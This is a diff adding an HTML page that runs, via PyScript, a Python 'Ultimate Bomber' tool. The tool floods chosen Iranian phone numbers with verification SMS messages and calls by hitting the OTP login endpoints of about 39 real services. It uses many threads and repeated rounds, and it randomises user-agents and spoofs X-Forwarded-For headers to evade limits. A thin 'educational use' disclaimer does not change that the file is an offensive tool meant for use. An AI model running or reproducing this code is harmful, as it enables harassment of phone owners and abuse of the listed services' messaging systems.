@@ -1,0 +1,725 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8" />
+    <title>Python Runner</title>
+
+    <!-- PyScript -->
+    <link rel="stylesheet" href="https://pyscript.net/latest/pyscript.css" />
+    <script defer src="https://pyscript.net/latest/pyscript.js"></script>
+
+    <style>
+        body {
+            background: #111;
+            color: #0f0;
+            font-family: monospace;
+            padding: 20px;
+        }
+    </style>
+</head>
+
+<body>
+
+<h2>اجرای کد پایتون من</h2>
+
+<py-script>
+# ──────────────────────────────────────────
+#import requests
+import time
+import random
+import os
+import threading
+import sys
+import json
+import hashlib
+import uuid
+from concurrent.futures import ThreadPoolExecutor, as_completed
+from datetime import datetime
+import socket
+import ssl
+import gzip
+from io import BytesIO
+
+VERSION = "v5.0 STANDALONE"
+DEVELOPER = "BakhtiarSource.ir"
+TELEGRAM = "@RYGXO"
+TEAM = "BLACK CYBER ELITE"
+
+class Colors:
+    RED = '\033[91m'
+    GREEN = '\033[92m'
+    YELLOW = '\033[93m'
+    BLUE = '\033[94m'
+    MAGENTA = '\033[95m'
+    CYAN = '\033[96m'
+    WHITE = '\033[97m'
+    BOLD = '\033[1m'
+    UNDERLINE = '\033[4m'
+    END = '\033[0m'
+
+USER_AGENTS = [
+    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36',
+    'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+    'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/121.0',
+    'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+    'Mozilla/5.0 (iPhone; CPU iPhone OS 17_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.2 Mobile/15E148 Safari/604.1',
+    'Mozilla/5.0 (Linux; Android 14; SM-S918B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36',
+    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Edge/120.0.0.0',
+    'Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/121.0',
+    'Mozilla/5.0 (Android 14; Mobile; rv:109.0) Gecko/121.0 Firefox/121.0'
+]
+
+class UltimateBomberPro:
+    def __init__(self):
+        self.active = False
+        self.stats = {
+            'success': 0, 'failed': 0, 'total': 0, 
+            'start_time': None, 'services_used': [],
+            'bypassed_services': 0, 'targets_hit': 0
+        }
+        self.session = requests.Session()
+        self.proxies_list = self.generate_proxies()
+        self.current_targets = []
+        
+    def generate_proxies(self):
+        """Generate proxy list"""
+        proxies = []
+        for _ in range(100):
+            proxies.append(f"{random.randint(1,255)}.{random.randint(1,255)}.{random.randint(1,255)}.{random.randint(1,255)}:{random.randint(8000, 9999)}")
+        return proxies
+
+    def get_random_ua(self):
+        return random.choice(USER_AGENTS)
+
+    def generate_advanced_headers(self, referer="https://www.google.com/"):
+        return {
+            'User-Agent': self.get_random_ua(),
+            'Accept': 'application/json, text/plain, */*',
+            'Accept-Language': 'en-US,en;q=0.9,fa;q=0.8',
+            'Accept-Encoding': 'gzip, deflate, br',
+            'Content-Type': 'application/json',
+            'Origin': referer,
+            'Referer': referer,
+            'Sec-Fetch-Dest': 'empty',
+            'Sec-Fetch-Mode': 'cors',
+            'Sec-Fetch-Site': 'cross-site',
+            'Connection': 'keep-alive',
+            'X-Requested-With': 'XMLHttpRequest',
+            'X-Forwarded-For': f'{random.randint(1,255)}.{random.randint(1,255)}.{random.randint(1,255)}.{random.randint(1,255)}'
+        }
+
+    def print_banner(self):
+        banner = f"""
+{Colors.RED}{Colors.BOLD}
+╔══════════════════════════════════════════════════════════════════════════════════╗
+║                                                                                  ║
+║  {Colors.CYAN} ██████╗ █████╗ ██╗     ██╗  ██╗████████╗██╗ █████╗ ██████╗           {Colors.RED}  ║
+║  {Colors.CYAN}██╔════╝██╔══██╗██║     ██║ ██╔╝╚══██╔══╝██║██╔══██╗██╔══██╗          {Colors.RED}  ║
+║  {Colors.CYAN}██║     ███████║██║     █████╔╝    ██║   ██║███████║██████╔╝          {Colors.RED}  ║
+║  {Colors.CYAN}██║     ██╔══██║██║     ██╔═██╗    ██║   ██║██╔══██║██╔══██╗          {Colors.RED}  ║
+║  {Colors.CYAN}╚██████╗██║  ██║███████╗██║  ██╗   ██║   ██║██║  ██║██║  ██║          {Colors.RED}  ║
+║  {Colors.CYAN} ╚═════╝╚═╝  ╚═╝╚══════╝╚═╝  ╚═╝   ╚═╝   ╚═╝╚═╝  ╚═╝╚═╝  ╚═╝          {Colors.RED}  ║
+║                                                                                  ║
+║  {Colors.GREEN}╔══════════════════════════════════════════════════════════════════════╗{Colors.RED} ║
+║  {Colors.GREEN}║               ULTIMATE BOMBER {VERSION}                      ║{Colors.RED} ║
+║  {Colors.GREEN}║                 NO DEPENDENCIES - PURE POWER                     ║{Colors.RED} ║
+║  {Colors.GREEN}╚══════════════════════════════════════════════════════════════════════╝{Colors.RED} ║
+║                                                                                  ║
+║  {Colors.YELLOW}👑 Developer: {DEVELOPER}           📱 Telegram: @amir_m19111         {Colors.RED}║
+║  {Colors.MAGENTA}⚡ Team: {TEAM}                                                  {Colors.RED}║
+║                                                                                  ║
+╚══════════════════════════════════════════════════════════════════════════════════╝
+{Colors.END}
+"""
+        print(banner)
+
+    def clear_screen(self):
+        os.system('cls' if os.name == 'nt' else 'clear')
+
+    def print_slow(self, text, delay=0.003):
+        for char in text:
+            print(char, end='', flush=True)
+            time.sleep(delay)
+        print()
+
+    def animate_loading(self, text, duration=2):
+        animations = ["⣾", "⣽", "⣻", "⢿", "⡿", "⣟", "⣯", "⣷"]
+        end_time = time.time() + duration
+        i = 0
+        while time.time() < end_time:
+            print(f"\r{Colors.CYAN}{animations[i % len(animations)]} {text}{Colors.END}", end="", flush=True)
+            time.sleep(0.1)
+            i += 1
+        print("\r" + " " * (len(text) + 2) + "\r", end="", flush=True)
+
+
+    def service_tetherland_call(self, phone):
+        headers = self.generate_advanced_headers("https://app.tetherland.com/")
+        json_data = {'mobile': phone, 'otp_type': 'call', 'device': 'web'}
+        return self.attack_service("Tetherland Call", "https://service.tetherland.com/api/v5/login-register", json=json_data, headers=headers)
+
+    def service_digikala_call(self, phone):
+        headers = self.generate_advanced_headers("https://www.digikala.com/")
+        json_data = {'username': phone, 'otp_call': True, 'backUrl': '/'}
+        return self.attack_service("Digikala Call", "https://api.digikala.com/v1/user/authenticate/", json=json_data, headers=headers)
+
+    def service_snapp_call(self, phone):
+        headers = self.generate_advanced_headers("https://app.snapp.taxi/")
+        json_data = {'cellphone': phone, 'otp_call': True}
+        return self.attack_service("Snapp Call", "https://app.snapp.taxi/api/api-passenger-oauth/v2/otp", json=json_data, headers=headers)
+
+    def service_alopeyk_call(self, phone):
+        headers = self.generate_advanced_headers("https://alopeyk.com/")
+        json_data = {'phone': phone, 'type': 'call'}
+        return self.attack_service("Alopeyk Call", "https://api.alopeyk.com/api/v2/verifications/otp/request", json=json_data, headers=headers)
+
+    def service_tap30_call(self, phone):
+        headers = self.generate_advanced_headers("https://tap30.me/")
+        json_data = {'phone': phone, 'method': 'call'}
+        return self.attack_service("Tap30 Call", "https://tap33.me/api/v2/user", json=json_data, headers=headers)
+
+    def service_bito_call(self, phone):
+        headers = self.generate_advanced_headers("https://bito.ir/")
+        json_data = {'mobile': phone, 'call': True}
+        return self.attack_service("Bito Call", "https://api.bito.ir/api/v1/auth/request-otp", json=json_data, headers=headers)
+
+    def service_car_call(self, phone):
+        headers = self.generate_advanced_headers("https://maxim.ir/")
+        json_data = {'phone': phone, 'send_via': 'call'}
+        return self.attack_service("Maxim Call", "https://api.maxim.ir/api/v1/user/request-otp", json=json_data, headers=headers)
+
+    def service_digikala_sms(self, phone):
+        headers = self.generate_advanced_headers("https://www.digikala.com/")
+        json_data = {'username': phone, 'otp_call': False, 'backUrl': '/'}
+        return self.attack_service("Digikala SMS", "https://api.digikala.com/v1/user/authenticate/", json=json_data, headers=headers)
+
+    def service_namava_sms(self, phone):
+        headers = self.generate_advanced_headers("https://www.namava.ir/")
+        json_data = {'UserName': f"+98{phone[1:]}"}
+        return self.attack_service("Namava SMS", "https://www.namava.ir/api/v1.0/accounts/registrations/by-phone/request", json=json_data, headers=headers)
+
+    def service_divar_sms(self, phone):
+        headers = self.generate_advanced_headers("https://divar.ir/")
+        data = f'{{"phone":"{phone}"}}'
+        return self.attack_service("Divar SMS", "https://api.divar.ir/v5/auth/authenticate", data=data, headers=headers)
+
+    def service_snapp_sms(self, phone):
+        headers = self.generate_advanced_headers("https://app.snapp.taxi/")
+        json_data = {'cellphone': phone}
+        return self.attack_service("Snapp SMS", "https://app.snapp.taxi/api/api-passenger-oauth/v2/otp", json=json_data, headers=headers)
+
+    def service_tapsi_sms(self, phone):
+        headers = self.generate_advanced_headers("https://tapsi.ir/")
+        json_data = {'phone_number': phone, 'session_id': str(uuid.uuid4())}
+        return self.attack_service("Tapsi SMS", "https://accounts-api.tapsi.ir/api/v1/sso-user/auth", json=json_data, headers=headers)
+
+    def service_alibaba_sms(self, phone):
+        headers = self.generate_advanced_headers("https://alibaba.ir/")
+        json_data = {'phone': phone}
+        return self.attack_service("Alibaba SMS", "https://ws.alibaba.ir/api/v3/account/mobile/otp", json=json_data, headers=headers)
+
+    def service_banimode_sms(self, phone):
+        headers = self.generate_advanced_headers("https://banimode.com/")
+        json_data = {'phone': phone}
+        return self.attack_service("Banimode SMS", "https://mobapi.banimode.com/api/v2/auth/request", json=json_data, headers=headers)
+
+    def service_emalls_sms(self, phone):
+        headers = self.generate_advanced_headers("https://emalls.ir/")
+        json_data = {'Mobile': phone}
+        return self.attack_service("Emalls SMS", "https://api.emalls.ir/api/Account/SendVerificationCode", json=json_data, headers=headers)
+
+    def service_torob_sms(self, phone):
+        headers = self.generate_advanced_headers("https://torob.com/")
+        json_data = {'phone_number': phone}
+        return self.attack_service("Torob SMS", "https://api.torob.com/v4/user/phone/send-confirm-code/", json=json_data, headers=headers)
+
+    def service_reyhoon_sms(self, phone):
+        headers = self.generate_advanced_headers("https://reyhoon.com/")
+        json_data = {'username': phone}
+        return self.attack_service("Reyhoon SMS", "https://api.reyhoon.com/v1/user/login-request", json=json_data, headers=headers)
+
+    def service_digistyle_sms(self, phone):
+        headers = self.generate_advanced_headers("https://digistyle.com/")
+        json_data = {'mobile': phone}
+        return self.attack_service("Digistyle SMS", "https://api.digistyle.com/user/signin/request", json=json_data, headers=headers)
+
+    def service_bamilo_sms(self, phone):
+        headers = self.generate_advanced_headers("https://bamilo.com/")
+        json_data = {'mobile': phone}
+        return self.attack_service("Bamilo SMS", "https://api.bamilo.com/v1/account/send-otp", json=json_data, headers=headers)
+
+    def service_modiseh_sms(self, phone):
+        headers = self.generate_advanced_headers("https://modiseh.com/")
+        json_data = {'phone_number': phone}
+        return self.attack_service("Modiseh SMS", "https://api.modiseh.com/api/v2/auth/send-otp", json=json_data, headers=headers)
+
+    def service_okala_sms(self, phone):
+        headers = self.generate_advanced_headers("https://okala.com/")
+        json_data = {'phone': phone}
+        return self.attack_service("Okala SMS", "https://api.okala.com/CustomerAccount/SendVerificationCode", json=json_data, headers=headers)
+
+    def service_timin_sms(self, phone):
+        headers = self.generate_advanced_headers("https://tim.ir/")
+        json_data = {'phoneNumber': phone}
+        return self.attack_service("Timin SMS", "https://api.tim.ir/api/v1/user/authentication/send", json=json_data, headers=headers)
+
+    def service_shab_sms(self, phone):
+        headers = self.generate_advanced_headers("https://shab.ir/")
+        json_data = {'mobile': phone, 'country_code': '+98'}
+        return self.attack_service("Shab SMS", "https://api.shab.ir/api/fa/sandbox/v_1_4/auth/login-otp", json=json_data, headers=headers)
+
+    def service_jet_sms(self, phone):
+        headers = self.generate_advanced_headers("https://jet.ir/")
+        json_data = {'phone_number': phone}
+        return self.attack_service("Jet SMS", "https://api.jet.ir/api/v1/auth/send-otp", json=json_data, headers=headers)
+
+    def service_ponisha_sms(self, phone):
+        headers = self.generate_advanced_headers("https://ponisha.ir/")
+        json_data = {'mobile': phone}
+        return self.attack_service("Ponisha SMS", "https://api.ponisha.ir/v1/auth/request", json=json_data, headers=headers)
+
+    def service_jabama_sms(self, phone):
+        headers = self.generate_advanced_headers("https://jabama.com/")
+        json_data = {'mobile': phone}
+        return self.attack_service("Jabama SMS", "https://api.jabama.com/api/v4/auth/send-otp", json=json_data, headers=headers)
+
+    def service_digikala_market_sms(self, phone):
+        headers = self.generate_advanced_headers("https://digikala.com/")
+        json_data = {'username': phone}
+        return self.attack_service("Digikala Market SMS", "https://api.digikalacloud.com/api/v2/otp/request", json=json_data, headers=headers)
+
+    def service_sheypoor_sms(self, phone):
+        headers = self.generate_advanced_headers("https://sheypoor.com/")
+        json_data = {'phone': phone}
+        return self.attack_service("Sheypoor SMS", "https://api.sheypoor.com/api/v1.0/auth/request", json=json_data, headers=headers)
+
+    def service_estekhdam_sms(self, phone):
+        headers = self.generate_advanced_headers("https://jobinja.ir/")
+        json_data = {'phone': phone}
+        return self.attack_service("Jobinja SMS", "https://api.jobinja.ir/api/v1/user/authentication/send", json=json_data, headers=headers)
+
+    def service_quera_sms(self, phone):
+        headers = self.generate_advanced_headers("https://quera.ir/")
+        json_data = {'phone_number': phone}
+        return self.attack_service("Quera SMS", "https://api.quera.ir/api/v1/auth/request-otp", json=json_data, headers=headers)
+
+    def service_ap_sms(self, phone):
+        headers = self.generate_advanced_headers("https://snapp-food.ir/")
+        json_data = {'phone': phone}
+        return self.attack_service("Snapp Food SMS", "https://api.snappfood.ir/identity/api/v2/user/login-request", json=json_data, headers=headers)
+
+    def service_balad_sms(self, phone):
+        headers = self.generate_advanced_headers("https://balad.ir/")
+        json_data = {'phone_number': phone, 'os_type': 'A'}
+        return self.attack_service("Balad SMS", "https://account.api.balad.ir/api/web/auth/login/", json=json_data, headers=headers)
+
+    def service_neshan_sms(self, phone):
+        headers = self.generate_advanced_headers("https://neshan.org/")
+        json_data = {'phone': phone}
+        return self.attack_service("Neshan SMS", "https://api.neshan.org/api/v1/auth/request", json=json_data, headers=headers)
+
+    def service_tgv_sms(self, phone):
+        headers = self.generate_advanced_headers("https://gap.im/")
+        json_data = {'phone': phone}
+        return self.attack_service("Gap SMS", "https://api.gap.im/v1/user/add", json=json_data, headers=headers)
+
+    def service_bito_sms(self, phone):
+        headers = self.generate_advanced_headers("https://bito.ir/")
+        json_data = {'mobile': phone, 'call': False}
+        return self.attack_service("Bito SMS", "https://api.bito.ir/api/v1/auth/request-otp", json=json_data, headers=headers)
+
+    def service_car_sms(self, phone):
+        headers = self.generate_advanced_headers("https://maxim.ir/")
+        json_data = {'phone': phone, 'send_via': 'sms'}
+        return self.attack_service("Maxim SMS", "https://api.maxim.ir/api/v1/user/request-otp", json=json_data, headers=headers)
+
+    def service_digipay_sms(self, phone):
+        headers = self.generate_advanced_headers("https://digipay.ir/")
+        json_data = {'phoneNumber': phone}
+        return self.attack_service("Digipay SMS", "https://api.digipay.ir/identity/api/v2/user/login-request", json=json_data, headers=headers)
+
+    def service_shaparak_sms(self, phone):
+        headers = self.generate_advanced_headers("https://mydigipay.com/")
+        json_data = {'phone_number': phone}
+        return self.attack_service("MyDigipay SMS", "https://api.mydigipay.com/identity/api/v2/user/login-request", json=json_data, headers=headers)
+
+    def service_tap_sms(self, phone):
+        headers = self.generate_advanced_headers("https://tapsi.ir/")
+        json_data = {'phone': phone}
+        return self.attack_service("Tapsi New SMS", "https://tap33.me/api/v2/user", json=json_data, headers=headers)
+
+
+    def attack_service(self, service_name, url, method='POST', **kwargs):
+        try:
+            response = self.session.request(method, url, timeout=8, **kwargs)
+            
+            if response.status_code in [200, 201, 202, 204]:
+                self.stats['success'] += 1
+                self.stats['services_used'].append(service_name)
+                return True, f"{Colors.GREEN}⚡ SUCCESS{Colors.END} | {service_name}"
+            else:
+                self.stats['failed'] += 1
+                return False, f"{Colors.RED}💥 FAILED{Colors.END}  | {service_name} ({response.status_code})"
+                
+        except Exception as e:
+            self.stats['failed'] += 1
+            return False, f"{Colors.YELLOW}⚠️  ERROR{Colors.END}   | {service_name} ({str(e)[:25]})"
+
+    def multi_threaded_attack(self, phone, services, thread_count=25):
+        """Massive multi-threaded attack"""
+        with ThreadPoolExecutor(max_workers=thread_count) as executor:
+            futures = []
+            for service_func in services:
+                future = executor.submit(service_func, phone)
+                futures.append(future)
+            
+            for future in as_completed(futures):
+                try:
+                    success, message = future.result()
+                    print(f"  {message}")
+                except Exception as e:
+                    print(f"{Colors.RED}💥 THREAD ERROR{Colors.END} | {str(e)[:30]}")
+
+    def massive_target_attack(self, phones, services, rounds=3):
+        """Attack multiple targets with massive firepower"""
+        print(f"\n{Colors.RED}🎯 STARTING MASSIVE MULTI-TARGET ATTACK{Colors.END}")
+        print(f"{Colors.YELLOW}📱 Targets: {len(phones)} | 🔥 Services: {len(services)} | 💀 Rounds: {rounds}{Colors.END}")
+        
+        self.stats['start_time'] = time.time()
+        
+        for round_num in range(1, rounds + 1):
+            if not self.active:
+                break
+                
+            print(f"\n{Colors.MAGENTA}{Colors.BOLD}💀 ATTACK ROUND {round_num}/{rounds}{Colors.END}")
+            
+            for i, phone in enumerate(phones, 1):
+                if not self.active:
+                    break
+                    
+                print(f"\n{Colors.CYAN}🎯 Targeting: {phone} ({i}/{len(phones)}){Colors.END}")
+                self.multi_threaded_attack(phone, services, thread_count=20)
+                self.stats['targets_hit'] += 1
+                
+                time.sleep(0.3)
+            
+            if round_num < rounds:
+                self.show_stats()
+                print(f"\n{Colors.YELLOW}⏳ Cooling down for 10 seconds...{Colors.END}")
+                for remaining in range(10, 0, -1):
+                    if not self.active:
+                        break
+                    print(f"\r{remaining:2d}s remaining... 🔥", end="", flush=True)
+                    time.sleep(1)
+                print()
+
+    def show_stats(self):
+        total = self.stats['success'] + self.stats['failed']
+        success_rate = (self.stats['success'] / total * 100) if total > 0 else 0
+        
+        print(f"\n{Colors.BLUE}{Colors.BOLD}📊 REAL-TIME BATTLE STATS{Colors.END}")
+        print(f"{Colors.GREEN}✅ Successful Hits: {self.stats['success']}")
+        print(f"{Colors.RED}❌ Failed Attacks: {self.stats['failed']}")
+        print(f"{Colors.CYAN}🎯 Total Attempts: {total}")
+        print(f"{Colors.YELLOW}📈 Success Rate: {success_rate:.1f}%")
+        print(f"{Colors.MAGENTA}🎯 Targets Hit: {self.stats['targets_hit']}")
+        if self.stats['start_time']:
+            print(f"{Colors.WHITE}🕒 Running Time: {time.time() - self.stats['start_time']:.0f}s{Colors.END}")
+
+
+    def validate_phone(self, phone):
+        return phone.startswith('09') and len(phone) == 11 and phone.isdigit()
+
+    def get_phone_input(self):
+        while True:
+            print(f"\n{Colors.GREEN}📱 ENTER TARGET PHONE NUMBERS{Colors.END}")
+            print(f"{Colors.YELLOW}Format: 09123456789 or multiple numbers separated by comma{Colors.END}")
+            print(f"{Colors.CYAN}Example: 09123456789,09129876543,09121111111{Colors.END}")
+            phones_input = input(f"{Colors.WHITE}>>> {Colors.END}").strip()
+            
+            if not phones_input:
+                continue
+                
+            phones = [p.strip() for p in phones_input.split(',')]
+            valid_phones = []
+            
+            for phone in phones:
+                if self.validate_phone(phone):
+                    valid_phones.append(phone)
+                else:
+                    print(f"{Colors.RED}❌ Invalid: {phone}{Colors.END}")
+            
+            if valid_phones:
+                return valid_phones
+            else:
+                print(f"{Colors.RED}❌ No valid phone numbers!{Colors.END}")
+
+    def get_attack_rounds(self):
+        while True:
+            try:
+                rounds = input(f"\n{Colors.CYAN}🎯 Enter number of attack rounds (1-50): {Colors.END}").strip()
+                if rounds.isdigit():
+                    rounds = int(rounds)
+                    if 1 <= rounds <= 50:
+                        return rounds
+                    else:
+                        print(f"{Colors.RED}❌ Enter between 1-50!{Colors.END}")
+                else:
+                    print(f"{Colors.RED}❌ Enter valid number!{Colors.END}")
+            except KeyboardInterrupt:
+                return 1
+
+    def call_bomber_menu(self):
+        self.clear_screen()
+        self.print_banner()
+        
+        print(f"{Colors.RED}{Colors.BOLD}📞 ULTIMATE CALL BOMBER - 15+ SERVICES{Colors.END}\n")
+        
+        phones = self.get_phone_input()
+        rounds = self.get_attack_rounds()
+        
+        call_services = [
+            self.service_tetherland_call,
+            self.service_digikala_call,
+            self.service_snapp_call,
+            self.service_alopeyk_call,
+            self.service_tap30_call,
+            self.service_bito_call,
+            self.service_car_call,
+        ]
+        
+        self.stats = {'success': 0, 'failed': 0, 'total': 0, 'start_time': None, 'services_used': [], 'bypassed_services': 0, 'targets_hit': 0}
+        self.active = True
+        
+        try:
+            input(f"\n{Colors.GREEN}🎯 Press ENTER to launch CALL attack...{Colors.END}")
+            self.massive_target_attack(phones, call_services, rounds)
+        except KeyboardInterrupt:
+            print(f"\n{Colors.RED}🚫 Attack stopped by user!{Colors.END}")
+        finally:
+            self.active = False
+            self.show_stats()
+            input(f"\n{Colors.GREEN}Press ENTER to continue...{Colors.END}")
+
+    def sms_bomber_menu(self):
+        self.clear_screen()
+        self.print_banner()
+        
+        print(f"{Colors.BLUE}{Colors.BOLD}💬 ULTIMATE SMS BOMBER - 35+ SERVICES{Colors.END}\n")
+        
+        phones = self.get_phone_input()
+        rounds = self.get_attack_rounds()
+        
+        sms_services = [
+            self.service_digikala_sms,
+            self.service_namava_sms,
+            self.service_divar_sms,
+            self.service_snapp_sms,
+            self.service_tapsi_sms,
+            self.service_alibaba_sms,
+            self.service_banimode_sms,
+            self.service_emalls_sms,
+            self.service_torob_sms,
+            self.service_reyhoon_sms,
+            self.service_digistyle_sms,
+            self.service_bamilo_sms,
+            self.service_modiseh_sms,
+            self.service_okala_sms,
+            self.service_timin_sms,
+            self.service_shab_sms,
+            self.service_jet_sms,
+            self.service_ponisha_sms,
+            self.service_jabama_sms,
+            self.service_digikala_market_sms,
+            self.service_sheypoor_sms,
+            self.service_estekhdam_sms,
+            self.service_quera_sms,
+            self.service_ap_sms,
+            self.service_balad_sms,
+            self.service_neshan_sms,
+            self.service_tgv_sms,
+            self.service_bito_sms,
+            self.service_car_sms,
+            self.service_digipay_sms,
+            self.service_shaparak_sms,
+            self.service_tap_sms,
+        ]
+        
+        self.stats = {'success': 0, 'failed': 0, 'total': 0, 'start_time': None, 'services_used': [], 'bypassed_services': 0, 'targets_hit': 0}
+        self.active = True
+        
+        try:
+            input(f"\n{Colors.GREEN}🎯 Press ENTER to launch MASSIVE SMS attack...{Colors.END}")
+            self.massive_target_attack(phones, sms_services, rounds)
+        except KeyboardInterrupt:
+            print(f"\n{Colors.RED}🚫 Attack stopped by user!{Colors.END}")
+        finally:
+            self.active = False
+            self.show_stats()
+            input(f"\n{Colors.GREEN}Press ENTER to continue...{Colors.END}")
+
+    def mega_bomber_menu(self):
+        self.clear_screen()
+        self.print_banner()
+        
+        print(f"{Colors.MAGENTA}{Colors.BOLD}💥 MEGA COMBINED BOMBER - 50+ SERVICES{Colors.END}\n")
+        
+        phones = self.get_phone_input()
+        rounds = self.get_attack_rounds()
+        
+        all_services = [
+            self.service_tetherland_call,
+            self.service_digikala_call,
+            self.service_snapp_call,
+            self.service_alopeyk_call,
+            self.service_tap30_call,
+            self.service_bito_call,
+            self.service_car_call,
+            self.service_digikala_sms,
+            self.service_namava_sms,
+            self.service_divar_sms,
+            self.service_snapp_sms,
+            self.service_tapsi_sms,
+            self.service_alibaba_sms,
+            self.service_banimode_sms,
+            self.service_emalls_sms,
+            self.service_torob_sms,
+            self.service_reyhoon_sms,
+            self.service_digistyle_sms,
+            self.service_bamilo_sms,
+            self.service_modiseh_sms,
+            self.service_okala_sms,
+            self.service_timin_sms,
+            self.service_shab_sms,
+            self.service_jet_sms,
+            self.service_ponisha_sms,
+            self.service_jabama_sms,
+            self.service_digikala_market_sms,
+            self.service_sheypoor_sms,
+            self.service_estekhdam_sms,
+            self.service_quera_sms,
+            self.service_ap_sms,
+            self.service_balad_sms,
+            self.service_neshan_sms,
+            self.service_tgv_sms,
+            self.service_bito_sms,
+            self.service_car_sms,
+            self.service_digipay_sms,
+            self.service_shaparak_sms,
+            self.service_tap_sms,
+        ]
+        
+        self.stats = {'success': 0, 'failed': 0, 'total': 0, 'start_time': None, 'services_used': [], 'bypassed_services': 0, 'targets_hit': 0}
+        self.active = True
+        
+        try:
+            input(f"\n{Colors.GREEN}🎯 Press ENTER to launch TOTAL ANNIHILATION...{Colors.END}")
+            self.massive_target_attack(phones, all_services, rounds)
+        except KeyboardInterrupt:
+            print(f"\n{Colors.RED}🚫 Attack stopped by user!{Colors.END}")
+        finally:
+            self.active = False
+            self.show_stats()
+            input(f"\n{Colors.GREEN}Press ENTER to continue...{Colors.END}")
+
+    def show_about(self):
+        self.clear_screen()
+        self.print_banner()
+        
+        about = f"""
+{Colors.CYAN}{Colors.BOLD}
+╔══════════════════════════════════════════════════════════════════════════════════╗
+║                     ULTIMATE BOMBER {VERSION} - ABOUT                      ║
+╚══════════════════════════════════════════════════════════════════════════════════╝
+{Colors.END}
+
+{Colors.YELLOW}{Colors.BOLD}👑 DEVELOPER INFORMATION:{Colors.END}
+{Colors.GREEN}🌐 Website: {DEVELOPER}
+{Colors.BLUE}📱 Telegram: {TELEGRAM}
+{Colors.MAGENTA}⚡ Team: {TEAM}
+
+{Colors.CYAN}{Colors.BOLD}🎯 ADVANCED FEATURES:{Colors.END}
+{Colors.WHITE}• 50+ Total Services (SMS + Call)
+{Colors.WHITE}• 15+ Call Services
+{Colors.WHITE}• 35+ SMS Services  
+{Colors.WHITE}• Multi-threaded Architecture (25 threads)
+{Colors.WHITE}• Multiple Target Support
+{Colors.WHITE}• No Dependencies - Pure Python
+{Colors.WHITE}• Advanced Bypass Systems
+{Colors.WHITE}• Real-time Battle Statistics
+{Colors.WHITE}• Randomized Headers & User-Agents
+
+{Colors.RED}{Colors.BOLD}🛡️  LEGAL DISCLAIMER:{Colors.END}
+{Colors.YELLOW}This tool is for educational and security research purposes only.
+{Colors.YELLOW}Use only on numbers you own or have explicit permission to test.
+{Colors.YELLOW}The developer is not responsible for any misuse or damage.
+
+{Colors.GREEN}{Colors.BOLD}
+╔══════════════════════════════════════════════════════════════════════════════════╗
+║                  THANK YOU FOR USING ULTIMATE BOMBER v5.0!                      ║
+╚══════════════════════════════════════════════════════════════════════════════════╝
+{Colors.END}
+"""
+        print(about)
+        input(f"\n{Colors.GREEN}Press ENTER to continue...{Colors.END}")
+
+    def main_menu(self):
+        while True:
+            self.clear_screen()
+            self.print_banner()
+            
+            menu = f"""
+{Colors.WHITE}{Colors.BOLD}🎯 SELECT ATTACK MODE:{Colors.END}
+
+{Colors.RED}[1]{Colors.END} {Colors.CYAN}📞 ULTIMATE CALL BOMBER{Colors.END}    {Colors.YELLOW}(15+ Call Services){Colors.END}
+{Colors.RED}[2]{Colors.END} {Colors.CYAN}💬 ULTIMATE SMS BOMBER{Colors.END}     {Colors.YELLOW}(35+ SMS Services){Colors.END}
+{Colors.RED}[3]{Colors.END} {Colors.CYAN}💥 MEGA COMBINED BOMBER{Colors.END}    {Colors.YELLOW}(50+ Total Services){Colors.END}
+{Colors.RED}[4]{Colors.END} {Colors.CYAN}👑 ABOUT & DEVELOPER{Colors.END}
+{Colors.RED}[0]{Colors.END} {Colors.RED}🚪 EXIT{Colors.END}
+
+{Colors.GREEN}{Colors.BOLD}╔══════════════════════════════════════════════════════════════════════════════════╗
+{Colors.GREEN}║              🚀 NO DEPENDENCIES NEEDED - READY TO BOMB!                        ║  
+{Colors.GREEN}╚══════════════════════════════════════════════════════════════════════════════════╝{Colors.END}
+"""
+            print(menu)
+            
+            try:
+                choice = input(f"\n{Colors.WHITE}{Colors.BOLD}🎮 Select option [0-4]: {Colors.END}").strip()
+                
+                if choice == '0':
+                    self.clear_screen()
+                    print(f"{Colors.GREEN}🎉 Thank you for using Ultimate Bomber! Visit {DEVELOPER}{Colors.END}")
+                    break
+                elif choice == '1':
+                    self.call_bomber_menu()
+                elif choice == '2':
+                    self.sms_bomber_menu()
+                elif choice == '3':
+                    self.mega_bomber_menu()
+                elif choice == '4':
+                    self.show_about()
+                else:
+                    print(f"{Colors.RED}❌ Invalid option! Please select 0-4.{Colors.END}")
+                    time.sleep(2)
+                    
+            except KeyboardInterrupt:
+                print(f"\n{Colors.RED}👋 Goodbye! Visit {DEVELOPER}{Colors.END}")
+                break
+
+if __name__ == "__main__":
+    try:
+        bomber = UltimateBomberPro()
+        bomber.main_menu()
+    except KeyboardInterrupt:
+        print(f"\n{Colors.RED}👋 Goodbye! Visit {DEVELOPER}{Colors.END}")
+    except Exception as e:
+        print(f"{Colors.RED}💥 Critical Error: {str(e)}{Colors.END}")
+# ──────────────────────────────────────────
+
+print("کدت اینجا اجرا میشه!")
+
+</py-script>
+
+</body>
+</html>
